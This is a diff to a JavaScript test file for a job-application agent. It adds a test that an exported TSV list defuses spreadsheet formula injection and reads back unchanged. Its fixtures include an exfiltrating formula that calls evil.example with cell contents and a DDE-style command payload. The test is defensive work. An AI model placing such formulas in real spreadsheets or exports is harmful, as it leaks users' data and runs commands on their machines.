@@ -129,8 +129,17 @@ test('installer: file-based agents into a sandbox home, then uninstall', () => {
   assert.ok(existsSync(join(home, 'job-agent', 'profile', 'profile.yml')), 'workspace kept');
 });
 
-import { readList, writeList, addRow, setSkip, putBack, waiting, ready, WAITING_MAX } from '../scripts/lib/apply-list.mjs';
+import { LIST_COLUMNS, readList, writeList, addRow, setSkip, putBack, waiting, ready, WAITING_MAX } from '../scripts/lib/apply-list.mjs';
 import { loadRegistry, setupMessage, agentDoc, keyConfigText } from '../scripts/lib/agents.mjs';
+
+test('a table opened in a spreadsheet runs nothing an employer wrote, and reads back as it was', () => {
+  const file = join(mkdtempSync(join(tmpdir(), 'ja-cells-')), 'apply-list.tsv');
+  const roles = ['=IMAGE("https://evil.example/"&A1)', '"=IMAGE(1)"', '+1 (555) 010-2030', '-2+3+cmd|x', '@Risk Engineer', '- called them', "'=already", 'Engineer = maker', '-5%'];
+  writeList(roles.map((role, i) => ({ id: String(i + 1), company: 'Acme', role, added_by: 'you', approved: 'yes', state: 'open' })), file);
+  const cells = rf(file, 'utf8').trim().split('\n').slice(1).map((line) => line.split('\t')[LIST_COLUMNS.indexOf('role')]);
+  for (const cell of cells) assert.ok(!/^"*[=+\-@]/.test(cell) || /^[+-][\d ().%-]+$/.test(cell), cell);
+  assert.deepEqual(readList(file).map((r) => r.role), roles.map((r) => (r === "'=already" ? '=already' : r)));
+});
 
 test('to-apply list: own adds are approved, agent picks wait, duplicates and the waiting cap', () => {
   const rows = [];
